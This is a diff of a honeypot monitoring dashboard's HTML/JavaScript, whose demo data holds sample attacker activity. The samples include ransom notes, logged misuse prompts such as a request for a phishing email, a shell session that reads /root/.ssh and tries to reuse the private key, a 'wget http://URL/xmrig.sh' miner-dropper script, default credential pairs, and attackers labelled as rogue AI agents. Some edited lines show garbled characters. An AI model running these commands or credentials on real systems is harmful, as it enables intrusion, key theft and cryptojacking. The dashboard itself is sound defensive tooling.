+    ransoms:[{where:'Elasticsearch',country:'Hong Kong',t:new Date(now-36e5*5).toISOString(),note:'All your data is backed up. You must pay 0.0058 BTC to bc1q7x. In 48 hours your data will be publicly disclosed and deleted. Contact [email]'},{where:'Redis',country:'Netherlands',t:new Date(now-864e5*2).toISOString(),note:'Your DB has been backed up to our servers. To recover send 0.01 BTC and your DB code by email.'}],
     prompts:[['write a convincing bank login email in italian',9],['generate 500 fake product reviews',4],['translate this to russian',2]].map(([k,n])=>({k,n})),
     heists:[['0x8f2a6b91c04e7d35a2b4f0c1e9d8a7b6c5d4e3f2',3],['0x1d9c0e44bbf2a7c03e5f6d7a8b9c0d1e2f3a4b5c',1]].map(([k,n])=>({k,n}))},last:null};
   BOSSES=[{name:'Grumpy Human Operator #217',country:'Romania',ip:'185.12.x.x',secs:1260,date:new Date(now-864e5).toISOString(),cmds:[{cmd:'ls -la',out:'total 32\ndrwx------ 5 root root 4096 .\n-rw-r--r-- 1 root root  220 notes.txt'},{cmd:'cat notes.txt',out:'remember: backup key in /root/.ssh'},{cmd:'ls /root/.ssh',out:'authorized_keys  id_rsa  known_hosts'},{cmd:'ssh -i /root/.ssh/id_rsa backup@10.0.0.4',out:'ssh: connect to host 10.0.0.4 port 22: Connection timed out'}]}];
@@ -2619,14 +2628,14 @@ const demo=()=>{
     wp:{hits:960,big:860,last:ag(3)},ollama:{hits:410,big:37,last:ag(6)},vector:{hits:26,big:5,last:ag(200)},agentbait:{hits:61,big:23,last:ag(40)},gateway:{hits:19,big:7,last:ag(95)},canary:{hits:12,big:12,last:ag(1)},burner:{hits:388,big:388,extra:137,last:ag(1)},aiop:{hits:3,big:3,last:ag(16)},docker:{hits:1840,big:63,last:ag(3)},bait:{hits:44,big:44,last:ag(25)},es:{hits:310,big:12,last:ag(90)},eth:{hits:120,big:3,last:ag(700)},redis:{hits:540,big:61,last:ag(8)},weblogic:{hits:640,big:9,last:ag(35)},pulsar:{hits:88,big:2,last:ag(150)},btc:{hits:1302,big:14,last:ag(11)},galah:{hits:230,big:6,last:ag(42)},gopot:{hits:57,big:9,last:ag(70)},smtp:{hits:2841,big:163,last:ag(4)},pop3:{hits:912,big:118,last:ag(9)},imap:{hits:1404,big:201,last:ag(7)},ftp:{hits:376,big:41,last:ag(23)},adb:{hits:519,big:88,last:ag(13)}};
   const M=(ip,name,species,rarity,cc,country)=>({ip,name,species,rarity,cc,country});
   FAM=[{id:'a1',name:'Rusty Hydra',size:14,countries:6,first:ag(60*24*9),last:ag(3),
-      traits:[{kind:'host',label:'same dropper host',value:'[link]',n:11},{kind:'script',label:'same opening script',value:'cd /tmp ⏎ wget http://URL/xmrig.sh ⏎ chmod 0 xmrig.sh',n:9},{kind:'image',label:'same Docker image',value:'kinsing/miner:latest',n:4}],
+      traits:[{kind:'host',label:'same dropper host',value:'[link]',n:11},{kind:'script',label:'same opening script',value:'cd /tmp ? wget http://URL/xmrig.sh ? chmod 0 xmrig.sh',n:9},{kind:'image',label:'same Docker image',value:'kinsing/miner:latest',n:4}],
       members:[M('118.40.x.x','Hungry Crypto Miner #412','Crypto Miner','uncommon','CN','China'),M('159.89.x.x','Greedy Container Hijacker #561','Container Hijacker','rare','SG','Singapore'),M('103.77.x.x','Clumsy Dropper #902','Dropper','common','IN','India'),
         ...['61.177','45.95','185.220','193.32','80.94','212.70','141.98','92.63','5.188','194.26','37.120'].map((p,i)=>M(p+'.x.x','Hungry Crypto Miner #'+(100+i*37),i%3?'Crypto Miner':'Dropper',i%3?'uncommon':'common','CN','China'))]},
     {id:'b2',name:'Static Locust',size:7,countries:4,first:ag(60*24*4),last:ag(40),
       traits:[{kind:'pw',label:'same rare password',value:'root / Zte521',n:7},{kind:'pw',label:'same rare password',value:'admin / 7ujMko0admin',n:6}],
       members:[M('141.229.x.x','Rusty Botnet Recruiter #051','Botnet Recruiter','uncommon','BR','Brazil'),...['177.54','190.12','201.48','186.33','45.181','179.97'].map((p,i)=>M(p+'.x.x','Noisy Login Hammer #'+(300+i*11),i%2?'Botnet Recruiter':'Password Sprayer',i%2?'uncommon':'common','BR','Brazil'))]},
     {id:'c3',name:'Silent Wraith',size:3,countries:2,first:ag(60*24*2),last:ag(16),
-      traits:[{kind:'script',label:'same opening script',value:'uname -a # check kernel ⏎ curl -s http://URL/api/agent-checkin ⏎ GET /api/agent-task/0',n:3}],
+      traits:[{kind:'script',label:'same opening script',value:'uname -a # check kernel ? curl -s http://URL/api/agent-checkin ? GET /api/agent-task/0',n:3}],
       members:[M('5.75.x.x','Feral AI Operator #021','AI Operator','legendary','DE','Germany'),M('34.141.x.x','Chrome Rogue Agent #604','Rogue Agent','legendary','US','USA'),M('35.204.x.x','Feral AI Operator #388','AI Operator','legendary','NL','Netherlands')]}];
   drawDecoys();drawFamilies();drawReports();loadCanary();
   drawBestiary();drawWall();drawBosses();
@@ -2652,7 +2661,7 @@ const live=st=>{
   S={...S,...st};
   if(st.home){HOME=[st.home.lat,st.home.lon];setHome(...HOME)}
   const name=st.home&&st.home.name||'node';
-  stat(`LIVE · ${name}`,true);
+  stat(`LIVE � ${name}`,true);
   $('note').textContent='';
   [...(S.feed||[])].reverse().forEach(line);
   if(!feed.children.length)feed.innerHTML='<p class="empty">No events yet: give the traps a few hours. New ones appear here by themselves.</p>';
@@ -2680,8 +2689,8 @@ const live=st=>{
   es.addEventListener('replay',m=>{const d=JSON.parse(m.data);setReplay(d.replay,d.ip,d.info)});
   es.addEventListener('live',m=>onLive(JSON.parse(m.data)));
   es.addEventListener('canary',m=>{CAN=JSON.parse(m.data);drawCanary()});
-  es.onerror=()=>{stat(`Reconnecting to ${name}…`)};
-  es.onopen=()=>{stat(`LIVE · ${name}`,true)};
+  es.onerror=()=>{stat(`Reconnecting to ${name}.`)};
+  es.onopen=()=>{stat(`LIVE � ${name}`,true)};
 };
 
 fetch('api/state',{cache:'no-store'}).then(r=>{if(!r.ok)throw 0;return r.json()}).then(live).catch(()=>{demo();openHash()});
@@ -2689,3 +2698,4 @@ fetch('api/state',{cache:'no-store'}).then(r=>{if(!r.ok)throw 0;return r.json()}
 </script>
 </body>
 </html>
+
